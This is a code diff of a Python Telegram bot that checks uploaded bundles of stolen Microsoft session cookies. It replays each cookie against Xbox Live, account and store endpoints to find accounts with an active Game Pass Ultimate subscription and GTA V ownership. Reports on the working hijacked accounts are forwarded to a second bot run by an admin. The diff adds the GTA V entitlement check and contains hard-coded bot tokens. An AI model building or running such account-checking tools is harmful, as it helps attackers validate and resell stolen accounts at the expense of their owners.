@@ -1,7 +1,6 @@
 # =========================================================================
 # XBOX CHECKER BOT — @Xboxkaizencheckerbot
-# Wraps the cookiex engine untouched. Sends hits to @Flexxboxbot.
-# Deploy: Railway free trial. Start: python main.py
+# Engine: strict active Ultimate + GTA5 ownership (entitlement-gated).
 # =========================================================================
 import os, sys, io, re, json, time, zipfile, tarfile, shutil, threading, traceback, tempfile, queue, random, string
 import concurrent.futures
@@ -29,14 +28,12 @@ except Exception:
 BOT_TOKEN = "9166293038:AAGI2NwTXVwTX-7Ndu7dQCOtHTzkLxabd4M"
 HITS_BOT_TOKEN = "8872438487:AAFg07ppOLktJGaKYXiY-niJgV-KPV7T5zE"
 ADMIN_ID = 8627710307
-HITS_CHAT_ID = None  # resolved at startup via get_me on hits bot -> forward via admin? see below
+HITS_CHAT_ID = None
 
-# Stack + container limits
 MAX_STACK = 40
 CONTAINERS = 5
 THREADS_PER_SCAN = 5
 
-# Anti-flood
 FLOOD_WINDOW = 8.0
 FLOOD_MAX_MSGS = 6
 
@@ -44,7 +41,7 @@ TMP_ROOT = "/tmp/xboxchecker"
 os.makedirs(TMP_ROOT, exist_ok=True)
 
 # =========================================================================
-# ===== COOKIEX ENGINE — verbatim core, paths routed to per-job dirs ======
+# ===== COOKIEX ENGINE — strict Ultimate + GTA5 ownership ==================
 # =========================================================================
 import requests, urllib3
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -57,6 +54,10 @@ RPS_URL = "https://user.auth.xboxlive.com/user/authenticate"
 XSTS_URL = "https://xsts.auth.xboxlive.com/xsts/authorize"
 PROFILE_URL = "https://profile.xboxlive.com/users/me/profile/settings"
 TITLEHUB_URL = "https://titlehub.xboxlive.com/users/xuid({xuid})/titles/titlehistory/decoration/Achievement,Image,Detail"
+# Commerce / entitlement endpoints for real ownership proof
+ENTITLEMENTS_URL = "https://licensing.mp.microsoft.com/v7.0/licenses/content"
+COLLECTIONS_URL = "https://collections.mp.microsoft.com/v6.0/collections/query"
+STORE_PURCHASE_URL = "https://purchase.mp.microsoft.com/v7.0/purchases"
 PROFILE_LANDING_URL = "https://account.microsoft.com/?ref=MeControl&refd=account.microsoft.com"
 SERVICES_PAGE_URL = "https://account.microsoft.com/services?lang=de-DE"
 BILLING_ORDERS_URL = "https://account.microsoft.com/billing/orders"
@@ -71,7 +72,14 @@ T_AUTH, T_API, T_WEB = 5, 6, 8
 USER_AGENT = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
               "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36")
 
-GTA6_NAMES = ("grand theft auto vi", "grand theft auto 6", "gta vi", "gta 6", "gta6")
+# --- STRICT HARD LOCK: GTA5 ONLY ---
+GTA_NAMES = ("grand theft auto v", "grand theft auto 5", "gta v", "gta 5", "gta5")
+GTA5_PRODUCT_IDS = {
+    "9NBLGGH5R558",  # GTA V Xbox One
+    "9NBLGGH5R559",  # GTA V + Shark Card bundle
+    "9NBLGGH5R560",  # GTA V Xbox 360 (legacy)
+    "BT6VG7KQN3K6",  # GTA V PC/Xbox bundle alt
+}
 GP_PRIORITY = (
     ("Game Pass Ultimate", ("game pass ultimate", "ultimate", "cfq7ttc0khs0")),
     ("PC Game Pass", ("pc game pass", "game pass for pc", "cfq7ttc0kgq8")),
@@ -84,8 +92,16 @@ DEAD_WORDS = ("expired","expirou","expirada","expirado","cancelled","canceled","
               "revoked","revogada","refunded","inactive","inativo","ended","finalizada","past due","past_due",
               "suspended","disabled","payment failed","payment_failed","unpaid","in grace","grace period",
               "abgelaufen","gekündigt","gekuendigt","storniert","inaktiv","beendet","deaktiviert",
-              "fehlgeschlagen","zahlung fehlgeschlagen","überfällig","ueberfaellig","gesperrt")
+              "fehlgeschlagen","zahlung fehlgeschlagen","überfällig","ueberfaellig","gesperrt",
+              "expiration","expire","outstanding","rejected","declined","chargeback","billing issue")
 ACTIVE_WORDS = ("active","aktiv","aktiviert","abonniert","läuft","laeuft","enabled","recurring","subscribed")
+HARD_KILL_FLAGS = (
+    "paymentFailed","isPaymentFailed","pastDue","isPastDue",
+    "inGracePeriod","isInGracePeriod","suspended","isSuspended",
+    "isExpired","expired","isCancelled","cancelled","isDisabled",
+    "isTerminated","terminated","renewalFailed","isRenewalFailed",
+    "billingSuspended","accountSuspended","disableAutoRenew","autoRenewFailed"
+)
 MONTH_MAP = {
     "jan":1,"jan.":1,"january":1,"januar":1,"ene":1,"enero":1,
     "feb":2,"feb.":2,"february":2,"februar":2,"febrero":2,
@@ -272,9 +288,10 @@ def entry_is_active(item):
     if not isinstance(item,dict): return False,"",""
     try: blob=json.dumps(item).lower()
     except: blob=str(item).lower()
-    for k in ("paymentFailed","isPaymentFailed","pastDue","isPastDue","inGracePeriod","isInGracePeriod","suspended","isSuspended"):
+    for k in HARD_KILL_FLAGS:
         v=item.get(k)
-        if v is True or (isinstance(v,str) and v.lower() in ("true","1","yes")): return False,"",f"flag:{k}"
+        if v is True or (isinstance(v,str) and v.lower() in ("true","1","yes")):
+            return False,"",f"kill_flag:{k}"
     if any(w in blob for w in DEAD_WORDS): return False,"","dead_word"
     status=str(item.get("status") or item.get("Status") or item.get("state") or item.get("State") or item.get("recurrenceState") or "").strip().lower()
     if any(w in status for w in DEAD_WORDS): return False,"",status
@@ -432,10 +449,141 @@ def fetch_profile_titles(session, xsts_token, uhs, xuid):
                     ach=t.get("achievement") or {}
                     if not ach: ach=(t.get("detail") or {}).get("achievement") or {}
                     titles.append({"name":(t.get("name") or "Unknown").strip(),
+                                   "titleId":t.get("titleId",""),
                                    "current_gs":int(ach.get("currentGamerscore",0) or 0),
                                    "total_gs":int(ach.get("totalGamerscore",0) or 0)})
         except: pass
     return profile,titles
+
+def check_gta5_ownership(session, entries, ms_tok, titles):
+    """
+    HARD OWNERSHIP GATE.
+    Only true if an explicit commerce/entitlement purchase record exists for GTA5.
+    Title history alone is NOT ownership.
+    """
+    owned = False
+    note = "no_proof"
+    xsts_commerce = ""
+    uhs = ""
+    if ms_tok:
+        rps_ok = None
+        for prefix in ("d=", "", "t="):
+            try:
+                xr = session.post(
+                    RPS_URL,
+                    json={"Properties": {"AuthMethod": "RPS", "SiteName": "user.auth.xboxlive.com",
+                                         "RpsTicket": f"{prefix}{ms_tok}"},
+                          "RelyingParty": "http://auth.xboxlive.com", "TokenType": "JWT"},
+                    headers={"Content-Type": "application/json", "Accept": "application/json"},
+                    timeout=T_API)
+            except Exception:
+                continue
+            if xr.status_code == 200:
+                rps_ok = xr.json()
+                break
+        if rps_ok:
+            uhs = rps_ok["DisplayClaims"]["xui"][0]["uhs"]
+            comm = xsts_authorize(session, rps_ok["Token"], "http://licensing.xboxlive.com")
+            if comm:
+                xsts_commerce = comm["Token"]
+
+    if xsts_commerce:
+        try:
+            coll_body = {
+                "beneficiaries": [{"identityType": "XUID", "identityValue": ""}],
+                "entitlementFilters": [],
+                "productIds": list(GTA5_PRODUCT_IDS),
+                "sandbox": "RETAIL",
+                "validityTypes": ["All"],
+            }
+            cr = session.post(
+                COLLECTIONS_URL,
+                json=coll_body,
+                headers={
+                    "Authorization": f"XBL3.0 x={uhs};{xsts_commerce}",
+                    "Content-Type": "application/json",
+                    "Accept": "application/json",
+                    "User-Agent": USER_AGENT,
+                },
+                timeout=T_API)
+            if cr.status_code == 200:
+                cj = cr.json()
+                items = cj.get("items") or cj.get("collections") or []
+                for it in items:
+                    pid = (it.get("productId") or "").upper()
+                    if pid in {p.upper() for p in GTA5_PRODUCT_IDS}:
+                        owned = True
+                        note = f"collections_owned:{pid}"
+                        break
+                if not owned and items:
+                    for it in items:
+                        blob = json.dumps(it).lower()
+                        if any(g in blob for g in GTA_NAMES):
+                            owned = True
+                            note = "collections_title_match"
+                            break
+        except Exception as e:
+            note = f"collections_exc:{type(e).__name__}"
+
+        if not owned:
+            try:
+                pr = session.get(
+                    STORE_PURCHASE_URL,
+                    headers={
+                        "Authorization": f"XBL3.0 x={uhs};{xsts_commerce}",
+                        "Accept": "application/json",
+                        "User-Agent": USER_AGENT,
+                    },
+                    timeout=T_API)
+                if pr.status_code == 200:
+                    pj = pr.json()
+                    blob = json.dumps(pj).lower()
+                    for pid in GTA5_PRODUCT_IDS:
+                        if pid.lower() in blob:
+                            owned = True
+                            note = f"purchase_owned:{pid}"
+                            break
+                    if not owned and any(g in blob for g in GTA_NAMES):
+                        owned = True
+                        note = "purchase_title_match"
+            except Exception as e:
+                note = f"purchase_exc:{type(e).__name__}"
+
+        if not owned:
+            try:
+                lr = session.post(
+                    ENTITLEMENTS_URL,
+                    json={
+                        "market": "US",
+                        "productIds": list(GTA5_PRODUCT_IDS),
+                        "sandbox": "RETAIL",
+                    },
+                    headers={
+                        "Authorization": f"XBL3.0 x={uhs};{xsts_commerce}",
+                        "Content-Type": "application/json",
+                        "Accept": "application/json",
+                        "User-Agent": USER_AGENT,
+                    },
+                    timeout=T_API)
+                if lr.status_code == 200:
+                    lj = lr.json()
+                    blob = json.dumps(lj).lower()
+                    if any(pid.lower() in blob for pid in GTA5_PRODUCT_IDS) and (
+                        '"owned":true' in blob or '"entitled":true' in blob or '"isowned":true' in blob
+                    ):
+                        owned = True
+                        note = "entitlement_license_owned"
+            except Exception as e:
+                note = f"license_exc:{type(e).__name__}"
+
+    if not owned:
+        for t in titles:
+            nm = (t.get("name") or "").lower()
+            if any(g in nm for g in GTA_NAMES) and t.get("current_gs", 0) > 0:
+                note = "title_history_only_not_ownership"
+                break
+
+    return owned, note
 
 def check_cookie(label, entries, cookie_block):
     session=requests.Session(); session.verify=False
@@ -517,35 +665,27 @@ def check_cookie(label, entries, cookie_block):
         chosen=tier_html or tier_xhr
         if billing_failed: chosen=""
 
-        if chosen:
+        # HARDCORE: only Ultimate counts
+        if chosen and "ultimate" in chosen.lower():
             if profile is None:
                 profile={"gamertag":"UNVERIFIED","gamerscore":"0","gs_int":0,"account_tier":"","real_name":"","country":""}; titles=[]
-            has_gta6=any(any(g in t["name"].lower() for g in GTA6_NAMES) for t in titles)
+            gta5_owned, gta5_note = check_gta5_ownership(session, entries, ms_tok, titles)
             all_act=active_from_hops+xhr_active
             exp_dates=[a.get("expiry") for a in all_act if a.get("expiry") and a.get("expiry")!="UNVERIFIED"]
             data={"email":label if "@" in label else "","gamertag":profile["gamertag"],"gamerscore":profile["gamerscore"],"gs_int":profile["gs_int"],
                   "xuid":extras[1] if len(extras)>1 else "N/A","country":profile["country"] or "UNVERIFIED","account_tier":profile["account_tier"],
                   "real_name":profile["real_name"],"titles":titles,"total_titles":len(titles),"has_gamepass":True,"gp_type":chosen,
                   "verified_expiry":max(exp_dates) if exp_dates else "UNVERIFIED","verify_note":"live_paid_active",
-                  "source":"services_api_subscriptions" if tier_xhr else "sso_hops", "has_gta6":has_gta6,"cookie_block":cookie_block}
-            return {"status":"gta6_with_sub" if has_gta6 else "gamepass","data":data}
-
-        if titles and any(any(g in t["name"].lower() for g in GTA6_NAMES) for t in titles):
-            if profile is None:
-                profile={"gamertag":"UNVERIFIED","gamerscore":"0","gs_int":0,"account_tier":"","real_name":"","country":""}
-            data={"email":label if "@" in label else "","gamertag":profile["gamertag"],"gamerscore":profile["gamerscore"],"gs_int":profile["gs_int"],
-                  "xuid":extras[1] if len(extras)>1 else "N/A","country":profile["country"] or "UNVERIFIED","account_tier":profile["account_tier"],
-                  "real_name":profile["real_name"],"titles":titles,"total_titles":len(titles),"has_gamepass":False,"gp_type":"NONE",
-                  "verified_expiry":"UNVERIFIED","verify_note":f"gta6_no_live_sub|{billing_note}","source":"titlehub_only",
-                  "has_gta6":True,"cookie_block":cookie_block}
-            return {"status":"gta6_no_sub","data":data}
+                  "source":"services_api_subscriptions" if tier_xhr else "sso_hops",
+                  "has_gta5":gta5_owned,"gta5_note":gta5_note,"cookie_block":cookie_block}
+            return {"status":"gta5_with_sub" if gta5_owned else "gamepass","data":data}
 
         dump_debug("no_live_active",label,
                    f"final_url={final_url}\nfinal_status={final_status}\nfinal_len={len(final_html)}\n"
                    f"tokens={list(tokens.keys())}\nactive_hops={len(active_from_hops)}\nxhr={len(xhr_active)}\n"
                    f"billing_failed={billing_failed} billing_note={billing_note}\n"
                    + "\n".join(logs+xhr_logs) + "\n--- RAW SUBSCRIPTIONS HEAD ---\n" + raw_dump)
-        return {"status":"expired","info":f"billing:{billing_note}|no_live_active"}
+        return {"status":"expired","info":f"billing:{billing_note}|no_live_ultimate"}
     except Exception as e:
         return {"status":"error","info":f"exc:{type(e).__name__}:{str(e)[:60]}"}
     finally:
@@ -557,7 +697,8 @@ def build_report(data,bucket,label):
            f"GAMERTAG       : {data.get('gamertag','N/A')}",f"XUID           : {data.get('xuid','N/A')}",f"COUNTRY        : {data.get('country','UNVERIFIED')}",
            f"GAMERSCORE     : {data.get('gamerscore','0')}",f"ACTIVE SUB     : {data.get('gp_type')}",f"NEXT CHARGE    : {data.get('verified_expiry','N/A')}",
            f"VERIFY NOTE    : {data.get('verify_note','')}",f"SOURCE         : {data.get('source','')}",f"VERIFIED TODAY : {TODAY}",
-           f"GTA 6          : {'OWNED' if data.get('has_gta6') else 'NOT OWNED'}",f"TOTAL TITLES   : {data.get('total_titles',0)}","=================================================="]
+           f"GTA 5          : {'OWNED' if data.get('has_gta5') else 'NOT OWNED'} ({data.get('gta5_note','')})",
+           f"TOTAL TITLES   : {data.get('total_titles',0)}","=================================================="]
     titles=data.get("titles",[])
     played=sorted([t for t in titles if t.get("current_gs",0)>0],key=lambda t:t.get("current_gs",0),reverse=True)
     if played:
@@ -613,7 +754,6 @@ def walk_txt_files(root):
     return out
 
 def parse_bundle_file(path):
-    """Return list of (label, entries, block) from one .txt."""
     try:
         with open(path, "r", encoding="utf-8", errors="ignore") as f:
             text = f.read()
@@ -623,7 +763,6 @@ def parse_bundle_file(path):
 
 def extract_bundles_from_text(text, fallback):
     out, seen = [], set()
-    # Split by common separators — many bundles per file
     chunks = re.split(r'(?m)^(?:={10,}|-{10,})\s*$', text)
     if len(chunks) <= 1:
         chunks = [text]
@@ -641,11 +780,6 @@ def extract_bundles_from_text(text, fallback):
     return out
 
 def prepare_job(uploaded_path, orig_name, job_dir):
-    """
-    Extract archive (if needed), validate MS cookies, split into bundles.
-    Returns (ok, list_of_txt_bundles, reason)
-      list_of_txt_bundles = [(label, entries, block), ...]
-    """
     os.makedirs(job_dir, exist_ok=True)
     work = os.path.join(job_dir, "extracted")
     os.makedirs(work, exist_ok=True)
@@ -687,7 +821,6 @@ def prepare_job(uploaded_path, orig_name, job_dir):
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode=None)
 hits_bot = telebot.TeleBot(HITS_BOT_TOKEN, parse_mode=None)
 
-# Per-user state
 user_state = {}
 state_lock = threading.Lock()
 
@@ -704,7 +837,6 @@ def check_flood(user_id):
     return False
 
 def send_hits_text(text, filename=None):
-    """Forward hits .txt content to second bot (to admin). No caption noise."""
     try:
         if filename:
             buf = io.BytesIO(text.encode("utf-8"))
@@ -719,11 +851,9 @@ def get_worker_slot(uid):
     st = user_state.setdefault(uid, {"stack": [], "running": False, "containers": 0})
     return st
 
-# 5 global containers for scans
 scan_semaphore = threading.Semaphore(CONTAINERS)
 
 def process_job(uid, job):
-    """Run one uploaded file through cookiex. job = dict with paths + info."""
     chat_id = job["chat_id"]
     orig_name = job["orig_name"]
     uploaded_path = job["uploaded_path"]
@@ -739,32 +869,20 @@ def process_job(uid, job):
         bot.send_message(chat_id, f"❌ {orig_name} rejected — {reason}")
         return
 
-    # Anti-flood pre-check (user-level)
     if check_flood(uid):
         bot.send_message(chat_id, "🚦 Slow down — rate limited. Try again in a few seconds.")
         return
 
-    # Acquire container
     with scan_semaphore:
         bot.send_message(chat_id, f"✅ {orig_name}\n📦 {reason}\n🔄 scanning...")
 
         hits_paths = {
-            "gta6_with_sub":     os.path.join(job_dir, "GTA6_WithSub.txt"),
-            "gamepass_ultimate": os.path.join(job_dir, "GamePass_Ultimate.txt"),
-            "pc_gamepass":       os.path.join(job_dir, "PC_GamePass.txt"),
-            "gamepass_essential":os.path.join(job_dir, "GamePass_Essential.txt"),
-            "gamepass_premium":  os.path.join(job_dir, "GamePass_Premium.txt"),
-            "gamepass_core":     os.path.join(job_dir, "GamePass_Core.txt"),
-            "gamepass_console":  os.path.join(job_dir, "GamePass_Console.txt"),
-            "gamepass_other":    os.path.join(job_dir, "GamePass_Other.txt"),
-            "gta6_no_sub":       os.path.join(job_dir, "GTA6_NoSub.txt"),
+            "gta5_with_sub":      os.path.join(job_dir, "GTA5_WithUltimate_ACTIVE.txt"),
+            "gamepass_ultimate":  os.path.join(job_dir, "GamePass_Ultimate_ACTIVE.txt"),
         }
-        expired_path = os.path.join(job_dir, "Expired.txt")
+        expired_path = os.path.join(job_dir, "Expired_Ignored.txt")
 
-        stats = {"checked": 0, "gta6_with_sub": 0, "gamepass": 0,
-                 "gp_ultimate": 0, "gp_pc": 0, "gp_essential": 0, "gp_premium": 0,
-                 "gp_core": 0, "gp_console": 0, "gta6_no_sub": 0, "expired": 0, "error": 0}
-
+        stats = {"checked": 0, "gta5_with_sub": 0, "ultimate": 0, "expired": 0, "error": 0}
         lock = threading.Lock()
         file_lock = threading.Lock()
 
@@ -776,30 +894,6 @@ def process_job(uid, job):
                 except Exception:
                     pass
 
-        def route_gp(data, label):
-            gp = data.get("gp_type", "").lower()
-            if "ultimate" in gp:
-                stats["gp_ultimate"] += 1
-                append(hits_paths["gamepass_ultimate"], build_report(data, "gamepass_ultimate_active", label))
-            elif "pc game pass" in gp or "game pass for pc" in gp:
-                stats["gp_pc"] += 1
-                append(hits_paths["pc_gamepass"], build_report(data, "pc_gamepass_active", label))
-            elif "essential" in gp:
-                stats["gp_essential"] += 1
-                append(hits_paths["gamepass_essential"], build_report(data, "gamepass_essential_active", label))
-            elif "premium" in gp:
-                stats["gp_premium"] += 1
-                append(hits_paths["gamepass_premium"], build_report(data, "gamepass_premium_active", label))
-            elif "core" in gp:
-                stats["gp_core"] += 1
-                append(hits_paths["gamepass_core"], build_report(data, "gamepass_core_active", label))
-            elif "console" in gp:
-                stats["gp_console"] += 1
-                append(hits_paths["gamepass_console"], build_report(data, "gamepass_console_active", label))
-            else:
-                stats["gamepass"] += 1
-                append(hits_paths["gamepass_other"], build_report(data, "gamepass_other_active", label))
-
         def worker(bundle):
             label, entries, block = bundle
             res = check_cookie(label, entries, block)
@@ -808,13 +902,11 @@ def process_job(uid, job):
                 stats["checked"] += 1
                 data = res.get("data", {})
                 if st == "gamepass":
-                    route_gp(data, label)
-                elif st == "gta6_with_sub":
-                    stats["gta6_with_sub"] += 1
-                    append(hits_paths["gta6_with_sub"], build_report(data, "gta6_with_sub_active", label))
-                elif st == "gta6_no_sub":
-                    stats["gta6_no_sub"] += 1
-                    append(hits_paths["gta6_no_sub"], build_report(data, "gta6_no_sub", label))
+                    stats["ultimate"] += 1
+                    append(hits_paths["gamepass_ultimate"], build_report(data, "gamepass_ultimate_active", label))
+                elif st == "gta5_with_sub":
+                    stats["gta5_with_sub"] += 1
+                    append(hits_paths["gta5_with_sub"], build_report(data, "gta5_with_ultimate_active", label))
                 elif st == "expired":
                     stats["expired"] += 1
                     append(expired_path, f"{label} | {res.get('info','')}")
@@ -829,16 +921,12 @@ def process_job(uid, job):
             traceback.print_exc()
         elapsed = time.time() - t0
 
-        # ---- summary to checker bot ----
         summary = (
             f"🏁 {orig_name}\n"
             f"⏱ {elapsed:.1f}s | ✅ {stats['checked']} checked\n"
-            f"Ultimate: {stats['gp_ultimate']} | PC: {stats['gp_pc']} | "
-            f"Ess: {stats['gp_essential']} | Prem: {stats['gp_premium']} | "
-            f"Core: {stats['gp_core']} | Con: {stats['gp_console']} | "
-            f"GP: {stats['gamepass']}\n"
-            f"GTA6 WithSub: {stats['gta6_with_sub']} | NoSub: {stats['gta6_no_sub']}\n"
-            f"Expired: {stats['expired']} | Err: {stats['error']}"
+            f"Ultimate: {stats['ultimate']}\n"
+            f"GTA5+Ult: {stats['gta5_with_sub']}\n"
+            f"Expired/Ignored: {stats['expired']} | Err: {stats['error']}"
         )
         try:
             bot.send_message(chat_id, summary)
@@ -847,10 +935,8 @@ def process_job(uid, job):
 
         # ---- forward HITS only (never expired) to second bot ----
         forward_map = [
-            ("GTA6_WithSub.txt",       hits_paths["gta6_with_sub"]),
-            ("GamePass_Essential.txt", hits_paths["gamepass_essential"]),
-            ("PC_GamePass.txt",        hits_paths["pc_gamepass"]),
-            ("GamePass_Ultimate.txt",  hits_paths["gamepass_ultimate"]),
+            ("GTA5_WithUltimate_ACTIVE.txt", hits_paths["gta5_with_sub"]),
+            ("GamePass_Ultimate_ACTIVE.txt", hits_paths["gamepass_ultimate"]),
         ]
         for nice_name, fpath in forward_map:
             if os.path.isfile(fpath) and os.path.getsize(fpath) > 0:
@@ -861,13 +947,11 @@ def process_job(uid, job):
                 except Exception:
                     pass
 
-    # cleanup this job's temp
     try:
         shutil.rmtree(job_dir, ignore_errors=True)
     except Exception:
         pass
 
-# ---- stack + automatic runner ----
 def add_to_stack(uid, job):
     st = user_state.setdefault(uid, {"stack": [], "running": False})
     if len(st["stack"]) >= MAX_STACK:
@@ -904,7 +988,7 @@ def kick_runner(uid):
 def _save_uploaded(message):
     uid = message.from_user.id
     chat_id = message.chat.id
-    file_obj = message.document or message.audio  # document covers zip/rar/7z/txt
+    file_obj = message.document or message.audio
     if not file_obj:
         return
     orig_name = getattr(file_obj, "file_name", "upload.bin") or "upload.bin"
@@ -951,6 +1035,7 @@ def on_start(message):
         "XBOX CHECKER\n"
         "Send .zip / .rar / .7z / .txt with MS cookie bundles.\n"
         "Auto-queue, auto-scan, hits forwarded. Expired never forwarded.\n"
+        "Hits: ACTIVE Ultimate + ACTIVE Ultimate with GTA5 ownership.\n"
         f"Stack limit: {MAX_STACK} | Containers: {CONTAINERS} | Threads/scan: {THREADS_PER_SCAN}")
 
 @bot.message_handler(func=lambda m: True)
